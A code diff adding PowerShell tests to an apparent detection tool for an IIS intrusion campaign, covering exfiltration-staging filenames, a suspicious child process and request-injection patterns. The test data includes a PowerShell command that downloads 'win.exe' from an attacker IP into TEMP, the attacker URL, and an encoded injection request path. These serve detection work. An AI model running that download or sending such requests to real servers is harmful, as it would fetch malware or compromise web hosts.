@@ -1,3 +1,18 @@
+                    $exfilTemp = Join-Path $temporary 'Temp'
+                    $exfilFile = Join-Path $exfilTemp 'nemesis_part_01.txt'
+                    'Synthetic partial' | Set-Content $exfilFile
+                    Assert-True (@(Get-NemesFileRule (Get-Item $exfilFile) $false $since $iocs | Where-Object Indicator -eq 'nemesis_part_*.txt').Count -eq 1) 'HarfangLab numeric exfil filename is TEMP-scoped'
+                    $exfilOutside = Join-Path $temporary 'nemesis_part_01.txt'
+                    'Synthetic partial' | Set-Content $exfilOutside
+                    Assert-True (@(Get-NemesFileRule (Get-Item $exfilOutside) $false $since $iocs | Where-Object Indicator -eq 'nemesis_part_*.txt').Count -eq 0) 'Exfil filename outside TEMP is not flagged'
+                Assert-True (Test-NemesExfilStagingFile 'C:\Windows\Temp\nemesis_part_01.txt') 'HarfangLab numeric exfil-staging filename in TEMP'
+                Assert-True (-not (Test-NemesExfilStagingFile 'C:\Windows\Temp\nemesis_part_x.txt')) 'Exfil-staging filename requires numeric suffix'
+                Assert-True (-not (Test-NemesExfilStagingFile 'C:\inetpub\wwwroot\nemesis_part_01.txt')) 'Exfil-staging filename requires TEMP directory'
+            Assert-True (@(Test-NemesProcess 'powershell.exe' 'w3wp.exe' 'powershell.exe -c "iwr http://160.119.71.127/bins/win.exe -OutFile %TEMP%\win.exe"') -contains 'IIS-SECOND-STAGE-WIN-EXE') 'Field Effect IIS PowerShell second-stage download'
+            Assert-True (-not (@(Test-NemesProcess 'powershell.exe' 'explorer.exe' 'iwr http://160.119.71.127/bins/win.exe -OutFile %TEMP%\win.exe') -contains 'IIS-SECOND-STAGE-WIN-EXE')) 'Second-stage download rule requires IIS worker parent'
+        Assert-True (@(Find-NemesTextIndicator 'GET http://160.119.71.127/bins/win.exe' $iocs | Where-Object type -eq 'ipv4').value -contains '160.119.71.127') 'Field Effect second-stage host IOC'
+        Assert-True (@(Find-NemesTextIndicator 'GET http://160.119.71.127/bins/win.exe' $iocs | Where-Object type -eq 'url').value -contains 'http://160.119.71.127/bins/win.exe') 'Field Effect exact second-stage URL'
+    Assert-True (@(Test-NemesRequest '/x%EF%BC%82,1)%E2%80%A8Shared%20Sub%20New/.../Windows/WinSxS/c/default.aspx') -contains 'IIS-REQUEST-INJECTION') 'Full-width U+FF02 request quote and encoded line separator'
 #requires -Version 5.1
 $ErrorActionPreference = 'Stop'
 Set-StrictMode -Version Latest
